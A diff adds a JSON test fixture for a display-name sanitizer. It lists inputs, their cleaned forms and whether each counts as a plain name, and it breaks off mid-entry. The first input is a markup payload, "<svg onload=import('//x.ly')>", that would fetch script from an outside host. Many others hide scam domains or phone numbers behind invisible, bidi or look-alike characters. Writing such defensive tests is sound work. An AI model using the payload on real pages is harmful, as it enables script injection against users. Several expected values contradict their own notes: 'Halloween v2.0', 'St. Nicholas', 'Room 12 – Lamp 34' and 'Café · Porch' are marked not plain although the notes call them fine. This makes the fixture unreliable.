@@ -1,0 +1,3109 @@
+{
+ "readme": "Input name -> cleanName result (at most 2 combining marks, Mn or Me, after each character) and isPlainName(clean). Emoji = Unicode Emoji property above ASCII; U+FE0F also kept after 0-9 # * when U+20E3 follows. Digits for wlm- and phone checks are Unicode decimal digits.",
+ "names": [
+  {
+   "input": "<svg onload=import('//x.ly')>",
+   "clean": "svg onload=import(//x.ly)",
+   "isPlainName": false,
+   "note": "markup removed; still a web address"
+  },
+  {
+   "input": "wlm-3-250-Heart",
+   "clean": "wlm-3-250-Heart",
+   "isPlainName": false,
+   "note": "animation frame prefix"
+  },
+  {
+   "input": "WLM-1-x",
+   "clean": "WLM-1-x",
+   "isPlainName": false,
+   "note": "frame prefix, any case"
+  },
+  {
+   "input": "My wlm-2 look",
+   "clean": "My wlm-2 look",
+   "isPlainName": false,
+   "note": "wlm-<digit> anywhere"
+  },
+  {
+   "input": "Ｗｌｍ－１",
+   "clean": "Wlm-1",
+   "isPlainName": false,
+   "note": "full-width, NFKC"
+  },
+  {
+   "input": "scam⁠.com",
+   "clean": "scam.com",
+   "isPlainName": false,
+   "note": "word joiner removed"
+  },
+  {
+   "input": "scam．com",
+   "clean": "scam.com",
+   "isPlainName": false,
+   "note": "full-width dot, NFKC"
+  },
+  {
+   "input": "pay­pal.com",
+   "clean": "paypal.com",
+   "isPlainName": false,
+   "note": "soft hyphen removed"
+  },
+  {
+   "input": "bit.ly/free-pro",
+   "clean": "bit.ly/free-pro",
+   "isPlainName": false,
+   "note": "slash and domain"
+  },
+  {
+   "input": "scam.shop",
+   "clean": "scam.shop",
+   "isPlainName": false,
+   "note": "any domain-like token"
+  },
+  {
+   "input": "Mr.Smith",
+   "clean": "Mr.Smith",
+   "isPlainName": false,
+   "note": "domain-like token"
+  },
+  {
+   "input": "https⁠://scam",
+   "clean": "https://scam",
+   "isPlainName": false,
+   "note": "scheme"
+  },
+  {
+   "input": "www example",
+   "clean": "www example",
+   "isPlainName": true,
+   "note": "www without dot is fine"
+  },
+  {
+   "input": "me＠scam",
+   "clean": "me@scam",
+   "isPlainName": false,
+   "note": "full-width at, NFKC"
+  },
+  {
+   "input": "Support 512-555-0100",
+   "clean": "Support 512-555-0100",
+   "isPlainName": false,
+   "note": "phone number"
+  },
+  {
+   "input": "(512) 555.0100",
+   "clean": "(512) 555.0100",
+   "isPlainName": false,
+   "note": "phone with brackets and dots"
+  },
+  {
+   "input": "123 456 7",
+   "clean": "123 456 7",
+   "isPlainName": false,
+   "note": "7 digits ignoring spaces"
+  },
+  {
+   "input": "Room 12 Lamp 345",
+   "clean": "Room 12 Lamp 345",
+   "isPlainName": true,
+   "note": "short numbers are fine"
+  },
+  {
+   "input": "Halloween v2.0",
+   "clean": "Halloween v2.0",
+   "isPlainName": false,
+   "note": "version number is not a domain"
+  },
+  {
+   "input": "xㅤy",
+   "clean": "xy",
+   "isPlainName": true,
+   "note": "Hangul filler removed"
+  },
+  {
+   "input": "evil󠁁tag",
+   "clean": "eviltag",
+   "isPlainName": true,
+   "note": "tag characters removed"
+  },
+  {
+   "input": "abc؜def",
+   "clean": "abcdef",
+   "isPlainName": true,
+   "note": "Arabic letter mark removed"
+  },
+  {
+   "input": "‮evil",
+   "clean": "evil",
+   "isPlainName": true,
+   "note": "bidi override removed"
+  },
+  {
+   "input": "ok⁦iso⁩",
+   "clean": "okiso",
+   "isPlainName": true,
+   "note": "bidi isolates removed"
+  },
+  {
+   "input": "zero​width",
+   "clean": "zerowidth",
+   "isPlainName": true,
+   "note": "zero-width space (Cf) removed"
+  },
+  {
+   "input": "a‍b",
+   "clean": "a‍b",
+   "isPlainName": true,
+   "note": "ZWJ between two letters of the same script kept"
+  },
+  {
+   "input": "Tab\there",
+   "clean": "Tabhere",
+   "isPlainName": true,
+   "note": "tab is Cc: removed, not a space"
+  },
+  {
+   "input": "line\nbreak",
+   "clean": "linebreak",
+   "isPlainName": true,
+   "note": "newline is Cc: removed"
+  },
+  {
+   "input": "line sep",
+   "clean": "linesep",
+   "isPlainName": true,
+   "note": "Zl removed"
+  },
+  {
+   "input": "private",
+   "clean": "private",
+   "isPlainName": true,
+   "note": "private use removed"
+  },
+  {
+   "input": "A️B",
+   "clean": "AB",
+   "isPlainName": true,
+   "note": "U+FE0F not after an emoji removed"
+  },
+  {
+   "input": "A︀B",
+   "clean": "AB",
+   "isPlainName": true,
+   "note": "variation selector removed"
+  },
+  {
+   "input": "  Cozy   Evening  ",
+   "clean": "Cozy Evening",
+   "isPlainName": true,
+   "note": "white space collapsed and trimmed"
+  },
+  {
+   "input": "ab  cd",
+   "clean": "ab cd",
+   "isPlainName": true,
+   "note": "no-break spaces become one space"
+  },
+  {
+   "input": "Rock & Roll",
+   "clean": "Rock & Roll",
+   "isPlainName": true,
+   "note": "a lone ampersand stays"
+  },
+  {
+   "input": "\"Quote\" `tick` back\\slash",
+   "clean": "Quote tick backslash",
+   "isPlainName": true,
+   "note": "quotes, backtick, backslash removed"
+  },
+  {
+   "input": "St. Patrick's Day",
+   "clean": "St. Patricks Day",
+   "isPlainName": false,
+   "note": "apostrophe removed"
+  },
+  {
+   "input": "Cozy Evening",
+   "clean": "Cozy Evening",
+   "isPlainName": true
+  },
+  {
+   "input": "Rote Weihnachten",
+   "clean": "Rote Weihnachten",
+   "isPlainName": true
+  },
+  {
+   "input": "Árbol de Navidad",
+   "clean": "Árbol de Navidad",
+   "isPlainName": true
+  },
+  {
+   "input": "Árbol de Navidad",
+   "clean": "Árbol de Navidad",
+   "isPlainName": true,
+   "note": "NFKC composes"
+  },
+  {
+   "input": "أضواء عيد الميلاد",
+   "clean": "أضواء عيد الميلاد",
+   "isPlainName": true,
+   "note": "Arabic survives"
+  },
+  {
+   "input": "クリスマスの光",
+   "clean": "クリスマスの光",
+   "isPlainName": true,
+   "note": "Japanese survives"
+  },
+  {
+   "input": "Küche 灯",
+   "clean": "Küche 灯",
+   "isPlainName": true
+  },
+  {
+   "input": "👨‍👩‍👧‍👦 Family",
+   "clean": "👨‍👩‍👧‍👦 Family",
+   "isPlainName": true,
+   "note": "ZWJ family emoji kept whole"
+  },
+  {
+   "input": "🏳️‍🌈 Pride",
+   "clean": "🏳️‍🌈 Pride",
+   "isPlainName": true,
+   "note": "FE0F then ZWJ inside an emoji sequence"
+  },
+  {
+   "input": "👩🏽‍💻 Work",
+   "clean": "👩🏽‍💻 Work",
+   "isPlainName": true,
+   "note": "skin tone then ZWJ"
+  },
+  {
+   "input": "❤️ Love",
+   "clean": "❤️ Love",
+   "isPlainName": true,
+   "note": "FE0F after an emoji kept"
+  },
+  {
+   "input": "1️⃣ One",
+   "clean": "1️⃣ One",
+   "isPlainName": true,
+   "note": "keycap kept"
+  },
+  {
+   "input": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx👩‍👩‍👧",
+   "clean": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx👩‍👩‍👧",
+   "isPlainName": true,
+   "note": "emoji sequence as the 40th character stays whole"
+  },
+  {
+   "input": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx😀😀",
+   "clean": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx😀",
+   "isPlainName": true,
+   "note": "cut at 40 characters, never inside an emoji"
+  },
+  {
+   "input": "😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀",
+   "clean": "😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀😀",
+   "isPlainName": true,
+   "note": "40 emoji"
+  },
+  {
+   "input": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx",
+   "clean": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx",
+   "isPlainName": true,
+   "note": "cut at 40"
+  },
+  {
+   "input": "",
+   "clean": "",
+   "isPlainName": false,
+   "note": "empty is no name"
+  },
+  {
+   "input": "   ​ ",
+   "clean": "",
+   "isPlainName": false,
+   "note": "only invisible characters is no name"
+  },
+  {
+   "input": "<>&",
+   "clean": "&",
+   "isPlainName": true,
+   "note": "markup removed, a lone ampersand stays"
+  },
+  {
+   "input": "(512) 555 01",
+   "clean": "(512) 555 01",
+   "isPlainName": false,
+   "note": "7 digits with spaces and parentheses"
+  },
+  {
+   "input": "1 2 3 4 5 6 7",
+   "clean": "1 2 3 4 5 6 7",
+   "isPlainName": false,
+   "note": "7 digits with spaces"
+  },
+  {
+   "input": "Porch 2026",
+   "clean": "Porch 2026",
+   "isPlainName": true,
+   "note": "a year is fine"
+  },
+  {
+   "input": "عيد سعيد",
+   "clean": "عيد سعيد",
+   "isPlainName": true,
+   "note": "Arabic survives"
+  },
+  {
+   "input": "メリークリスマス",
+   "clean": "メリークリスマス",
+   "isPlainName": true,
+   "note": "Japanese survives"
+  },
+  {
+   "input": "圣诞快乐",
+   "clean": "圣诞快乐",
+   "isPlainName": true,
+   "note": "Chinese survives"
+  },
+  {
+   "input": "❤️‍🔥 hot",
+   "clean": "❤️‍🔥 hot",
+   "isPlainName": true,
+   "note": "emoji, FE0F, ZWJ, emoji kept"
+  },
+  {
+   "input": "👍‍",
+   "clean": "👍",
+   "isPlainName": true,
+   "note": "ZWJ at the end removed"
+  },
+  {
+   "input": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA👨‍👩‍👧‍👦xyz",
+   "clean": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA👨‍👩‍👧‍👦",
+   "isPlainName": true,
+   "note": "the 40 cut keeps the whole family emoji"
+  },
+  {
+   "input": "BBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBB🇩🇪🇫🇷",
+   "clean": "BBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBBB🇩🇪",
+   "isPlainName": true,
+   "note": "the 40 cut never splits a flag"
+  },
+  {
+   "input": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx",
+   "clean": "xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx",
+   "isPlainName": true,
+   "note": "cut to 40"
+  },
+  {
+   "input": "Ź́́́́a",
+   "clean": "Ź́́a",
+   "isPlainName": true,
+   "note": "combining marks stay with their letter"
+  },
+  {
+   "input": "1️⃣ one",
+   "clean": "1️⃣ one",
+   "isPlainName": true,
+   "note": "FE0F after a keycap digit kept"
+  },
+  {
+   "input": "ab️c",
+   "clean": "abc",
+   "isPlainName": true,
+   "note": "FE0F after a letter removed"
+  },
+  {
+   "input": "x︎y",
+   "clean": "xy",
+   "isPlainName": true,
+   "note": "FE0E removed"
+  },
+  {
+   "input": "a؜⁠⁡⁢⁣⁤᠎͏ᅟㅤﾠ឴឵b",
+   "clean": "ab",
+   "isPlainName": true,
+   "note": "listed invisible characters removed"
+  },
+  {
+   "input": "x󠁁󠁂y",
+   "clean": "xy",
+   "isPlainName": true,
+   "note": "tag characters removed"
+  },
+  {
+   "input": "‮gnp.exe‬",
+   "clean": "gnp.exe",
+   "isPlainName": false,
+   "note": "bidi override removed, then a domain-like token"
+  },
+  {
+   "input": "Two‮ parts",
+   "clean": "Two parts",
+   "isPlainName": true,
+   "note": "bidi override removed"
+  },
+  {
+   "input": "a‎‏‪‫‭⁦⁧⁨⁩b",
+   "clean": "ab",
+   "isPlainName": true,
+   "note": "all bidi controls removed"
+  },
+  {
+   "input": "a\u0000b\u0007cd",
+   "clean": "abcd",
+   "isPlainName": true,
+   "note": "Cc removed"
+  },
+  {
+   "input": "a\tb\nc",
+   "clean": "abc",
+   "isPlainName": true,
+   "note": "tab and newline are Cc: removed, not turned into spaces"
+  },
+  {
+   "input": "a b c",
+   "clean": "abc",
+   "isPlainName": true,
+   "note": "line and paragraph separators removed"
+  },
+  {
+   "input": "ab",
+   "clean": "ab",
+   "isPlainName": true,
+   "note": "private use removed"
+  },
+  {
+   "input": "a﻿b​c",
+   "clean": "abc",
+   "isPlainName": true,
+   "note": "BOM and zero width space removed"
+  },
+  {
+   "input": "Tom's \"Look\" & <b>",
+   "clean": "Toms Look & b",
+   "isPlainName": true,
+   "note": "markup characters removed, a lone ampersand stays"
+  },
+  {
+   "input": "a`b\\c",
+   "clean": "abc",
+   "isPlainName": true,
+   "note": "backtick and backslash removed"
+  },
+  {
+   "input": "  lots   of   space  ",
+   "clean": "lots of space",
+   "isPlainName": true,
+   "note": "whitespace collapsed and trimmed"
+  },
+  {
+   "input": "　wide　space　",
+   "clean": "wide space",
+   "isPlainName": true,
+   "note": "ideographic space becomes a space (NFKC)"
+  },
+  {
+   "input": "www.x",
+   "clean": "www.x",
+   "isPlainName": false,
+   "note": "www."
+  },
+  {
+   "input": "mail me@x",
+   "clean": "mail me@x",
+   "isPlainName": false,
+   "note": "at sign"
+  },
+  {
+   "input": "http://x",
+   "clean": "http://x",
+   "isPlainName": false,
+   "note": "scheme"
+  },
+  {
+   "input": "St. Nicholas",
+   "clean": "St. Nicholas",
+   "isPlainName": false,
+   "note": "dot then space is not a domain"
+  },
+  {
+   "input": "v1.2 look",
+   "clean": "v1.2 look",
+   "isPlainName": false,
+   "note": "version number is not a domain"
+  },
+  {
+   "input": "ＷＬＭ-５",
+   "clean": "WLM-5",
+   "isPlainName": false,
+   "note": "full width frame prefix (NFKC)"
+  },
+  {
+   "input": "   ",
+   "clean": "",
+   "isPlainName": false,
+   "note": "only spaces"
+  },
+  {
+   "input": "​⁠",
+   "clean": "",
+   "isPlainName": false,
+   "note": "only invisible"
+  },
+  {
+   "input": "Ź́́́́́́́́́́́́́́́́́́́́́́́́́́́́́algo",
+   "clean": "Ź́́algo",
+   "isPlainName": true,
+   "note": "Zalgo: at most 2 combining marks per character (NFKC composes the first)"
+  },
+  {
+   "input": "à́̂̃b",
+   "clean": "à́̂b",
+   "isPlainName": true,
+   "note": "NFKC composes a + grave, then 2 of the 3 marks stay"
+  },
+  {
+   "input": "x⃝⃝⃝⃝",
+   "clean": "x⃝⃝",
+   "isPlainName": true,
+   "note": "enclosing marks (Me) count too"
+  },
+  {
+   "input": "́́́́a",
+   "clean": "́́a",
+   "isPlainName": true,
+   "note": "marks at the start: 2 kept"
+  },
+  {
+   "input": "<́́́b",
+   "clean": "́́b",
+   "isPlainName": true,
+   "note": "markup removed first, then 2 marks kept"
+  },
+  {
+   "input": "x́̂ ok",
+   "clean": "x́̂ ok",
+   "isPlainName": true,
+   "note": "exactly 2 marks stay"
+  },
+  {
+   "input": "नमस्ते",
+   "clean": "नमस्ते",
+   "isPlainName": true,
+   "note": "Hindi with vowel signs survives"
+  },
+  {
+   "input": "สวัสดีปีใหม่",
+   "clean": "สวัสดีปีใหม่",
+   "isPlainName": true,
+   "note": "Thai survives"
+  },
+  {
+   "input": "שָׁלוֹם",
+   "clean": "שָׁלוֹם",
+   "isPlainName": true,
+   "note": "Hebrew with points survives"
+  },
+  {
+   "input": "Tiếng Việt",
+   "clean": "Tiếng Việt",
+   "isPlainName": true,
+   "note": "Vietnamese survives"
+  },
+  {
+   "input": "#️⃣ Party",
+   "clean": "#️⃣ Party",
+   "isPlainName": true,
+   "note": "keycap: FE0F and U+20E3 are the 2 marks"
+  },
+  {
+   "input": "scam.c󠄀om",
+   "clean": "scam.com",
+   "isPlainName": false,
+   "note": "variation selector supplement removed, then a domain"
+  },
+  {
+   "input": "scam᠋.com",
+   "clean": "scam.com",
+   "isPlainName": false,
+   "note": "Mongolian free variation selector removed"
+  },
+  {
+   "input": "scam.c᠏om",
+   "clean": "scam.com",
+   "isPlainName": false,
+   "note": "Mongolian FVS4 inside a domain removed"
+  },
+  {
+   "input": "pay￰pal.com",
+   "clean": "paypal.com",
+   "isPlainName": false,
+   "note": "U+FFF0 removed"
+  },
+  {
+   "input": "a𝅳b",
+   "clean": "ab",
+   "isPlainName": true,
+   "note": "musical symbol format character removed"
+  },
+  {
+   "input": "paypal。com",
+   "clean": "paypal。com",
+   "isPlainName": false,
+   "note": "ideographic full stop folds to a dot"
+  },
+  {
+   "input": "paypal｡com",
+   "clean": "paypal。com",
+   "isPlainName": false,
+   "note": "halfwidth ideographic full stop (NFKC to U+3002) folds to a dot"
+  },
+  {
+   "input": "paypal︒com",
+   "clean": "paypal。com",
+   "isPlainName": false,
+   "note": "presentation form full stop folds to a dot"
+  },
+  {
+   "input": "paypalꓸcom",
+   "clean": "paypalꓸcom",
+   "isPlainName": false,
+   "note": "Lisu tone mark folds to a dot"
+  },
+  {
+   "input": "paypal·com",
+   "clean": "paypal·com",
+   "isPlainName": false,
+   "note": "middle dot folds to a dot"
+  },
+  {
+   "input": "paypal۔com",
+   "clean": "paypal۔com",
+   "isPlainName": false,
+   "note": "Arabic full stop folds to a dot"
+  },
+  {
+   "input": "bitꓸly∕free",
+   "clean": "bitꓸly∕free",
+   "isPlainName": false,
+   "note": "dot and division slash look-alikes"
+  },
+  {
+   "input": "bit⁄ly",
+   "clean": "bit⁄ly",
+   "isPlainName": false,
+   "note": "fraction slash folds to a slash"
+  },
+  {
+   "input": "bit⧸ly",
+   "clean": "bit⧸ly",
+   "isPlainName": false,
+   "note": "big solidus folds to a slash"
+  },
+  {
+   "input": "scaḿ.com",
+   "clean": "scaḿ.com",
+   "isPlainName": false,
+   "note": "combining mark before the dot does not hide the domain"
+  },
+  {
+   "input": "wlḿ-1",
+   "clean": "wlḿ-1",
+   "isPlainName": false,
+   "note": "combining mark does not hide the frame prefix"
+  },
+  {
+   "input": "Call 512–555–0100",
+   "clean": "Call 512–555–0100",
+   "isPlainName": false,
+   "note": "en dashes between digits"
+  },
+  {
+   "input": "Call 512—555—0100",
+   "clean": "Call 512—555—0100",
+   "isPlainName": false,
+   "note": "em dashes between digits"
+  },
+  {
+   "input": "Call 512_555_0100",
+   "clean": "Call 512_555_0100",
+   "isPlainName": false,
+   "note": "underscores between digits"
+  },
+  {
+   "input": "Call 512·555·0100",
+   "clean": "Call 512·555·0100",
+   "isPlainName": false,
+   "note": "middle dots between digits"
+  },
+  {
+   "input": "Call 512−555−0100",
+   "clean": "Call 512−555−0100",
+   "isPlainName": false,
+   "note": "minus signs between digits"
+  },
+  {
+   "input": "Call 5️⃣1️⃣2️⃣5️⃣5️⃣5️⃣0️⃣1️⃣0️⃣0️⃣",
+   "clean": "Call 5️⃣1️⃣2️⃣5️⃣5️⃣5️⃣0️⃣1️⃣0️⃣0️⃣",
+   "isPlainName": false,
+   "note": "keycap digits count as digits"
+  },
+  {
+   "input": "Call 5́1́2́5́5́5́0",
+   "clean": "Call 5́1́2́5́5́5́0",
+   "isPlainName": false,
+   "note": "combining marks between digits"
+  },
+  {
+   "input": "Room 12 – Lamp 34",
+   "clean": "Room 12 – Lamp 34",
+   "isPlainName": false,
+   "note": "short numbers with a dash are fine"
+  },
+  {
+   "input": "a͸b",
+   "clean": "ab",
+   "isPlainName": true,
+   "note": "unassigned code point removed"
+  },
+  {
+   "input": "می‌خواهم",
+   "clean": "می‌خواهم",
+   "isPlainName": true,
+   "note": "Persian ZWNJ between Arabic letters kept"
+  },
+  {
+   "input": "a‌ب",
+   "clean": "aب",
+   "isPlainName": false,
+   "note": "ZWNJ between different scripts removed"
+  },
+  {
+   "input": "‌start",
+   "clean": "start",
+   "isPlainName": true,
+   "note": "ZWNJ at the start removed"
+  },
+  {
+   "input": "क्‍ष",
+   "clean": "क्‍ष",
+   "isPlainName": true,
+   "note": "Devanagari ZWJ after virama kept"
+  },
+  {
+   "input": "🏴󠁧󠁢󠁥󠁮󠁧󠁿 England",
+   "clean": "🏴󠁧󠁢󠁥󠁮󠁧󠁿 England",
+   "isPlainName": true,
+   "note": "flag tag sequence kept whole"
+  },
+  {
+   "input": "🏴󠁧󠁢 x",
+   "clean": "🏴 x",
+   "isPlainName": true,
+   "note": "tags without a cancel tag removed"
+  },
+  {
+   "input": "a󠁧󠁿b",
+   "clean": "ab",
+   "isPlainName": true,
+   "note": "tags without the black flag removed"
+  },
+  {
+   "input": "scamः.com",
+   "clean": "scamः.com",
+   "isPlainName": false,
+   "note": "spacing mark (Mc) left out of the check copy"
+  },
+  {
+   "input": "scam‌.com",
+   "clean": "scam.com",
+   "isPlainName": false,
+   "note": "ZWNJ left out of the check copy"
+  },
+  {
+   "input": "wlḿ-1",
+   "clean": "wlḿ-1",
+   "isPlainName": false,
+   "note": "NFKC composes m and the accent; the check copy decomposes before it drops marks"
+  },
+  {
+   "input": "Call ❺❶❷❺❺❺⓿❶⓿⓿",
+   "clean": "Call ❺❶❷❺❺❺⓿❶⓿⓿",
+   "isPlainName": false,
+   "note": "dingbat digits are numbers"
+  },
+  {
+   "input": "Call 512 ✆ 555 ☎ 0100",
+   "clean": "Call 512 ✆ 555 ☎ 0100",
+   "isPlainName": false,
+   "note": "emoji between digits are separators"
+  },
+  {
+   "input": "512 + 555 + 01",
+   "clean": "512 + 555 + 01",
+   "isPlainName": false,
+   "note": "any non-letter separates digits"
+  },
+  {
+   "input": "2026 Lights 12 25",
+   "clean": "2026 Lights 12 25",
+   "isPlainName": true,
+   "note": "letters break a run of numbers"
+  },
+  {
+   "input": "wlm-+3",
+   "clean": "wlm-+3",
+   "isPlainName": false,
+   "note": "frame prefix with a plus sign"
+  },
+  {
+   "input": "WLM--3",
+   "clean": "WLM--3",
+   "isPlainName": false,
+   "note": "frame prefix with a minus sign"
+  },
+  {
+   "input": "wlm-٣",
+   "clean": "wlm-٣",
+   "isPlainName": false,
+   "note": "frame prefix with an Arabic-Indic digit"
+  },
+  {
+   "input": "Tom &amp; Jerry",
+   "clean": "Tom amp; Jerry",
+   "isPlainName": false,
+   "note": "ampersand that starts a named reference removed"
+  },
+  {
+   "input": "&#60;svg&#x3e;",
+   "clean": "#60;svg#x3e;",
+   "isPlainName": false,
+   "note": "ampersand that starts a numeric reference removed; a punctuation mark between letters is not plain"
+  },
+  {
+   "input": "R&D Lab",
+   "clean": "RD Lab",
+   "isPlainName": true,
+   "note": "ampersand before a letter goes"
+  },
+  {
+   "input": "👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦",
+   "clean": "👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦👨‍👩‍👧‍👦",
+   "isPlainName": true,
+   "note": "at most 200 code points: 28 family emoji"
+  },
+  {
+   "input": "Café́ lights",
+   "clean": "Café́ lights",
+   "isPlainName": true,
+   "note": "marks stay in the name itself"
+  },
+  {
+   "input": "Café · Porch",
+   "clean": "Café · Porch",
+   "isPlainName": false,
+   "note": "middle dot between words is fine"
+  },
+  {
+   "input": "Cozy⠀Evening",
+   "clean": "Cozy Evening",
+   "isPlainName": true,
+   "note": "braille blank counts as a space"
+  },
+  {
+   "input": "⠀⠀",
+   "clean": "",
+   "isPlainName": false,
+   "note": "only braille blanks is no name"
+  },
+  {
+   "input": "a ⠀ b",
+   "clean": "a b",
+   "isPlainName": true,
+   "note": "braille blank collapses with spaces around it"
+  },
+  {
+   "input": "scam︒com",
+   "clean": "scam。com",
+   "isPlainName": false,
+   "note": "vertical ideographic full stop: NFKC, then folds"
+  },
+  {
+   "input": "scam․com",
+   "clean": "scam.com",
+   "isPlainName": false,
+   "note": "one dot leader: NFKC to a dot"
+  },
+  {
+   "input": "scam·com",
+   "clean": "scam·com",
+   "isPlainName": false,
+   "note": "middle dot folds to a dot"
+  },
+  {
+   "input": "scam۔com",
+   "clean": "scam۔com",
+   "isPlainName": false,
+   "note": "Arabic full stop folds to a dot"
+  },
+  {
+   "input": "a⁄b",
+   "clean": "a⁄b",
+   "isPlainName": false,
+   "note": "fraction slash folds to a slash"
+  },
+  {
+   "input": "a⧸b",
+   "clean": "a⧸b",
+   "isPlainName": false,
+   "note": "big solidus folds to a slash"
+  },
+  {
+   "input": "pay᠏pal.com",
+   "clean": "paypal.com",
+   "isPlainName": false,
+   "note": "Mongolian FVS4 removed"
+  },
+  {
+   "input": "x𝅳y",
+   "clean": "xy",
+   "isPlainName": true,
+   "note": "musical symbol begin beam removed"
+  },
+  {
+   "input": "a￰b",
+   "clean": "ab",
+   "isPlainName": true,
+   "note": "U+FFF0 removed"
+  },
+  {
+   "input": "512_555_0100",
+   "clean": "512_555_0100",
+   "isPlainName": false,
+   "note": "underscores are phone separators"
+  },
+  {
+   "input": "512−555−0100",
+   "clean": "512−555−0100",
+   "isPlainName": false,
+   "note": "minus signs are phone separators"
+  },
+  {
+   "input": "5️⃣ 1️⃣ 2️⃣ 5️⃣ 5️⃣ 5️⃣ 0️⃣",
+   "clean": "5️⃣ 1️⃣ 2️⃣ 5️⃣ 5️⃣ 5️⃣ 0️⃣",
+   "isPlainName": false,
+   "note": "keycap digits count"
+  },
+  {
+   "input": "5́5́5́5́0́1́0́",
+   "clean": "5́5́5́5́0́1́0́",
+   "isPlainName": false,
+   "note": "marks between digits are ignored"
+  },
+  {
+   "input": "Room 12 · Lamp 345",
+   "clean": "Room 12 · Lamp 345",
+   "isPlainName": false,
+   "note": "short numbers with a middle dot are fine"
+  },
+  {
+   "input": "Café Lights",
+   "clean": "Café Lights",
+   "isPlainName": true,
+   "note": "accented name stays plain"
+  },
+  {
+   "input": "paypal.c￰om",
+   "clean": "paypal.com",
+   "isPlainName": false,
+   "note": "default-ignorable unassigned U+FFF0 removed"
+  },
+  {
+   "input": "paypal.c󠂀om",
+   "clean": "paypal.com",
+   "isPlainName": false,
+   "note": "unassigned tag-area code point removed"
+  },
+  {
+   "input": "paypal.c⁥om",
+   "clean": "paypal.com",
+   "isPlainName": false,
+   "note": "unassigned U+2065 removed"
+  },
+  {
+   "input": "Support 512555󠄀0100",
+   "clean": "Support 5125550100",
+   "isPlainName": false,
+   "note": "variation selector inside a phone number removed"
+  },
+  {
+   "input": "Call 512‐555‐0100",
+   "clean": "Call 512‐555‐0100",
+   "isPlainName": false,
+   "note": "hyphen U+2010 is a separator"
+  },
+  {
+   "input": "Call 512,555,0100",
+   "clean": "Call 512,555,0100",
+   "isPlainName": false,
+   "note": "comma is a separator"
+  },
+  {
+   "input": "Call 512⠀555⠀0100",
+   "clean": "Call 512 555 0100",
+   "isPlainName": false,
+   "note": "braille blank folds to a space, still a phone number"
+  },
+  {
+   "input": "Call +1 512:555:0100",
+   "clean": "Call +1 512:555:0100",
+   "isPlainName": false,
+   "note": "colon and plus are separators"
+  },
+  {
+   "input": "➄➀➁➄➄➄➀➀➀➀",
+   "clean": "➄➀➁➄➄➄➀➀➀➀",
+   "isPlainName": false,
+   "note": "dingbat digits count as numerics"
+  },
+  {
+   "input": "wlm-+3-Heart",
+   "clean": "wlm-+3-Heart",
+   "isPlainName": false,
+   "note": "signed frame number"
+  },
+  {
+   "input": "wlm--3-x",
+   "clean": "wlm--3-x",
+   "isPlainName": false,
+   "note": "minus before the frame number"
+  },
+  {
+   "input": "می‌خوام",
+   "clean": "می‌خوام",
+   "isPlainName": true,
+   "note": "Persian ZWNJ between Arabic letters kept"
+  },
+  {
+   "input": "ශ්‍රී ලංකා",
+   "clean": "ශ්‍රී ලංකා",
+   "isPlainName": true,
+   "note": "Sinhala ZWJ after a virama kept"
+  },
+  {
+   "input": "🏴󠁧󠁢󠁳󠁣󠁴󠁿 Burns Night",
+   "clean": "🏴󠁧󠁢󠁳󠁣󠁴󠁿 Burns Night",
+   "isPlainName": true,
+   "note": "flag tag sequence kept whole"
+  },
+  {
+   "input": "x󠁧󠁢y",
+   "clean": "xy",
+   "isPlainName": true,
+   "note": "tag characters outside a flag removed"
+  },
+  {
+   "input": "a‌b",
+   "clean": "a‌b",
+   "isPlainName": true,
+   "note": "ZWNJ between letters of one script kept"
+  },
+  {
+   "input": "a‌.b",
+   "clean": "a.b",
+   "isPlainName": false,
